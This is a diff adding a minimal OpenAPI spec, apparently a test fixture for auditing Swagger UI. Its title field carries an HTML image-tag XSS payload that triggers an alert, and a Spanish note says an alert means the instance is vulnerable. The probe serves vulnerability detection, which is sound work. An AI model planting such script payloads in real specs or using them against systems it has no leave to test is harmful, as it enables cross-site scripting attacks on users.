@@ -1,0 +1,19 @@
+{
+  "openapi": "3.0.0",
+  "info": {
+    "title": "API Audit Test <img src=x onerror=alert('Swagger_XSS_Detected')>",
+    "version": "1.0.0",
+    "description": "Si ves un alert, esta instancia es vulnerable."
+  },
+  "paths": {
+    "/test": {
+      "get": {
+        "responses": {
+          "200": {
+            "description": "OK"
+          }
+        }
+      }
+    }
+  }
+}
